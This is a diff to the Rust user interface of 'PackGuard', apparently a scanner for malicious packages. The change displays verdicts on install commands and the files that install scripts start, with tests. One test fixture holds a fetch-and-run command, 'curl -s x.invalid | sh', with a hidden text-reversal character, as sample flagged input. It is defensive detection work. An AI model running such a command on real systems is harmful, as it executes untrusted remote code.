@@ -4,7 +4,9 @@ use gpui::{
     AnyElement, App, ClickEvent, Context, Div, FontWeight, IntoElement, SharedString, Window, div,
     point, prelude::*, px, rgb, rgba, uniform_list,
 };
-use packguard_core::report::{CountAnswer, CountShape, PackageResult, Verdict, View};
+use packguard_core::report::{
+    CommandAnswer, CountAnswer, CountShape, InstallTrace, PackageResult, Started, Verdict, View,
+};
 use packguard_glass::PanelStyle;
 
 use crate::{
@@ -23,6 +25,8 @@ const CODE_ROW: f32 = 18.0;
 const CODE_COLUMNS: usize = 72;
 const BOX_WIDTH: f32 = 720.0;
 const SHAPE_LETTERS: usize = 130;
+const COMMAND_LETTERS: usize = 120;
+const STARTED_SHOWN: usize = 4;
 const SHAPES_TITLE: &str = "What weighed most in the count model's score";
 const SHAPES_NOTE: &str = "Shapes of code and their weight. None of them is a reason on its own.";
 
@@ -72,17 +76,118 @@ fn three(value: Option<f64>) -> String {
 fn count_text(answer: &CountAnswer) -> String {
     let (score, limit) = (answer.score, answer.threshold);
     if answer.flagged {
-        let mut file = packguard_core::packages::clean(&answer.file);
-        let letters = file.chars().count();
-        if letters > 48 {
-            file = std::iter::once('…')
-                .chain(file.chars().skip(letters - 47))
-                .collect();
-        }
+        let file = file_text(&answer.file);
         format!("flagged: built like malware, {score:.3} (limit {limit:.3}), in {file}")
     } else {
         format!("did not flag, {score:.3} (limit {limit:.3})")
     }
+}
+
+/// Returns the name of a file of the scanned package with signs that hide or reorder text replaced, and only the end of
+/// a long one.
+fn file_text(name: &str) -> String {
+    let file = packguard_core::packages::clean(name);
+    let letters = file.chars().count();
+    if letters <= 48 {
+        return file;
+    }
+    std::iter::once('…')
+        .chain(file.chars().skip(letters - 47))
+        .collect()
+}
+
+/// Returns what the count model of install commands found, in one line, with the commands it flagged.
+fn command_text(answer: &CommandAnswer) -> String {
+    let limit = answer.threshold;
+    let Some(score) = answer.score else {
+        return "no commands of its own to judge".into();
+    };
+    if !answer.flagged {
+        return format!("did not flag, {score:.3} (limit {limit:.3})");
+    }
+    let words = answer.text.split_whitespace().collect::<Vec<_>>().join(" ");
+    let mut text: String = packguard_core::packages::clean(&words);
+    if text.chars().count() > COMMAND_LETTERS {
+        text = text.chars().take(COMMAND_LETTERS - 1).collect();
+        text.push('…');
+    }
+    format!("flagged: built like malware, {score:.3} (limit {limit:.3}): {text}")
+}
+
+/// Returns the first of the things that install scripts start and that `is_wanted` picks, with what `text` says of each.
+fn started_text(
+    trace: &InstallTrace,
+    is_wanted: impl Fn(&Started) -> bool,
+    text: impl Fn(&Started) -> String,
+) -> Option<String> {
+    let found: Vec<&Started> = trace.items.iter().filter(|item| is_wanted(item)).collect();
+    let shown: Vec<String> = found
+        .iter()
+        .take(STARTED_SHOWN)
+        .map(|item| text(item))
+        .collect();
+    let is_cut = found.len() > shown.len() || trace.total > trace.items.len() as u64;
+    let more = if is_cut { ", and more" } else { "" };
+    (!shown.is_empty()).then(|| format!("{}{more}", shown.join(", ")))
+}
+
+/// Returns the lines on what install scripts start: what was followed, what the keyword rule says about started
+/// JavaScript, and what could not be read, which is never a reason to flag.
+fn trace_facts(trace: &InstallTrace) -> Vec<(&'static str, String)> {
+    let name = |item: &Started| match item.kind.as_str() {
+        "script" => format!("npm run {}", file_text(&item.name)),
+        _ => file_text(&item.name),
+    };
+    let mut facts = Vec::new();
+    if let Some(text) = started_text(trace, |item| item.kind != "unread", name) {
+        facts.push(("Install scripts start", text));
+    }
+    let flagged = started_text(
+        trace,
+        |item| item.flagged,
+        |item| {
+            let hits: Vec<&str> = item.hits.split_whitespace().map(hit_text).collect();
+            format!("{}: {}", file_text(&item.name), hits.join(", "))
+        },
+    );
+    if let Some(text) = flagged {
+        let note = if trace.votes { "" } else { " (does not count)" };
+        facts.push(("Keywords in started files", format!("{text}{note}")));
+    }
+    let unread = started_text(
+        trace,
+        |item| item.kind == "unread",
+        |item| {
+            if item.name.is_empty() {
+                return item.reason.clone();
+            }
+            format!("{} ({})", file_text(&item.name), item.reason)
+        },
+    );
+    if let Some(text) = unread {
+        facts.push(("Started but not read", text));
+    }
+    facts
+}
+
+/// Returns the lines on install scripts: what the count model says about their commands and what they start.
+fn script_facts(result: &PackageResult) -> Vec<(&'static str, String)> {
+    let model = result.script_model.as_ref();
+    let mut facts: Vec<_> = model
+        .map(|answer| ("Install-command count model", command_text(answer)))
+        .into_iter()
+        .collect();
+    facts.extend(result.install_trace.iter().flat_map(trace_facts));
+    facts
+}
+
+/// Returns the height the lines on install scripts take in the box, about.
+fn script_facts_height(result: &PackageResult) -> f32 {
+    let lines = |text: &str| text.chars().count() / 56 + 1;
+    let rows = script_facts(result);
+    rows.iter()
+        .map(|(_, text)| lines(text) as f32 * 21.0 + 4.0)
+        .sum()
 }
 
 /// Returns a code shape as it is shown. It is made from the scanned package, so it is treated like its file's name,
@@ -151,6 +256,15 @@ fn shape_list(shapes: &[CountShape]) -> Div {
         .child(div().child(SHAPES_TITLE))
         .child(note(SHAPES_NOTE).text_size(px(12.5)))
         .children(rows)
+}
+
+/// Returns what the install-script rule says. Next to the count model of install commands it only explains.
+fn rule_text(result: &PackageResult) -> &'static str {
+    match &result.script_model {
+        Some(answer) if answer.keywords => "would flag, but the count model decides",
+        _ if result.install_rule => "fired",
+        _ => "did not fire",
+    }
 }
 
 /// Returns what a word of the install-script rule stands for.
@@ -419,8 +533,10 @@ impl PackGuard {
             .count_model
             .as_ref()
             .map_or(&[][..], |answer| &answer.shapes);
+        let scripts_height = script_facts_height(result);
+        let scrolls = !shapes.is_empty() || scripts_height > 0.0;
         let tall = if result.chunks.is_empty() {
-            356.0 + shapes_height(shapes)
+            356.0 + shapes_height(shapes) + scripts_height
         } else {
             height - top - 2.0 * EDGE
         }
@@ -471,12 +587,13 @@ impl PackGuard {
             .child(div().child(verdict_reason(result)))
             .child(self.facts(result))
             .when(!shapes.is_empty(), |content| {
-                content.overflow_y_scroll().child(shape_list(shapes))
+                content.child(shape_list(shapes))
             })
             .when(!result.chunks.is_empty(), |content| {
                 let code = self.code(result, detail.chunk, cx);
-                content.child(code.when(!shapes.is_empty(), |code| code.min_h(px(220.0))))
-            });
+                content.child(code.when(scrolls, |code| code.min_h(px(220.0))))
+            })
+            .when(scrolls, |content| content.overflow_y_scroll());
         let mut style = PanelStyle::new(26.0, 14.0).opacity((grown * 3.0).min(1.0));
         style.tint[3] = 0.62;
         let boxed = grow(content, style, detail.origin, grown);
@@ -518,11 +635,7 @@ impl PackGuard {
         }
         if result.install_rule || !result.rule_hits.is_empty() {
             let hits: Vec<&str> = result.rule_hits.iter().map(|hit| hit_text(hit)).collect();
-            let fired = if result.install_rule {
-                "fired"
-            } else {
-                "did not fire"
-            };
+            let fired = rule_text(result);
             let hits = if hits.is_empty() {
                 String::new()
             } else {
@@ -530,6 +643,7 @@ impl PackGuard {
             };
             facts.push(("Install-script rule", format!("{fired}{hits}")));
         }
+        facts.extend(script_facts(result));
         if let Some(answer) = &result.count_model {
             facts.push(("JavaScript count model", count_text(answer)));
         }
@@ -585,12 +699,7 @@ impl PackGuard {
     }
 
     /// Shows one flagged piece of code on a solid panel, only as text, with buttons for the others.
-    fn code(
-        &self,
-        result: &PackageResult,
-        shown: usize,
-        cx: &mut Context<Self>,
-    ) -> Div {
+    fn code(&self, result: &PackageResult, shown: usize, cx: &mut Context<Self>) -> Div {
         let count = result.chunks.len();
         let shown = shown.min(count - 1);
         let chunk = &result.chunks[shown];
@@ -719,6 +828,69 @@ mod tests {
         assert!(text.chars().count() < 120 && text.ends_with("\u{fffd}/b.js"));
         answer.flagged = false;
         assert!(count_text(&answer).starts_with("did not flag"));
+    }
+
+    #[test]
+    fn the_model_of_install_commands_shows_what_it_flagged_and_hides_nothing() {
+        let mut answer = CommandAnswer {
+            score: Some(2.5),
+            threshold: 1.0,
+            flagged: true,
+            keywords: true,
+            text: "curl -s x.invalid\n | sh \u{202e}".into(),
+        };
+        let text = command_text(&answer);
+        assert!(text.starts_with("flagged") && text.contains("curl -s x.invalid | sh \u{fffd}"));
+        answer.text = "a ".repeat(5000);
+        assert!(command_text(&answer).chars().count() < COMMAND_LETTERS + 80);
+        let mut result = PackageResult::bare(1, "a", "1.0.0", "a".into(), Verdict::Safe);
+        assert_eq!(rule_text(&result), "did not fire");
+        result.install_rule = true;
+        assert_eq!(rule_text(&result), "fired");
+        result.script_model = Some(answer.clone());
+        assert!(rule_text(&result).ends_with("the count model decides"));
+        answer.flagged = false;
+        assert!(command_text(&answer).starts_with("did not flag"));
+        answer.score = None;
+        assert!(!command_text(&answer).contains("flag"));
+    }
+
+    #[test]
+    fn what_install_scripts_start_is_listed_and_the_unread_is_no_reason() {
+        let item = |name: &str, kind: &str| Started {
+            name: name.into(),
+            kind: kind.into(),
+            ..Default::default()
+        };
+        let mut trace = InstallTrace {
+            items: vec![item("a\u{202e}.dat", "js"), item("setup", "script")],
+            total: 2,
+            ..Default::default()
+        };
+        assert_eq!(
+            trace_facts(&trace),
+            [(
+                "Install scripts start",
+                "a\u{fffd}.dat, npm run setup".into()
+            )]
+        );
+        trace.items[0].flagged = true;
+        trace.items[0].hits = "net host".into();
+        let facts = trace_facts(&trace);
+        assert!(facts[1].1.contains("uses the network, reads the host"));
+        assert!(facts[1].1.ends_with("(does not count)"));
+        trace.votes = true;
+        assert!(!trace_facts(&trace)[1].1.contains("does not count"));
+        let unread = Started {
+            reason: "it is not JavaScript or a shell file".into(),
+            ..item("setup.py", "unread")
+        };
+        trace.items = vec![unread; 9];
+        trace.total = 30;
+        let facts = trace_facts(&trace);
+        assert!(facts.len() == 1 && facts[0].0 == "Started but not read");
+        assert!(facts[0].1.ends_with(", and more") && facts[0].1.matches("setup.py").count() == 4);
+        assert!(trace_facts(&InstallTrace::default()).is_empty());
     }
 
     #[test]
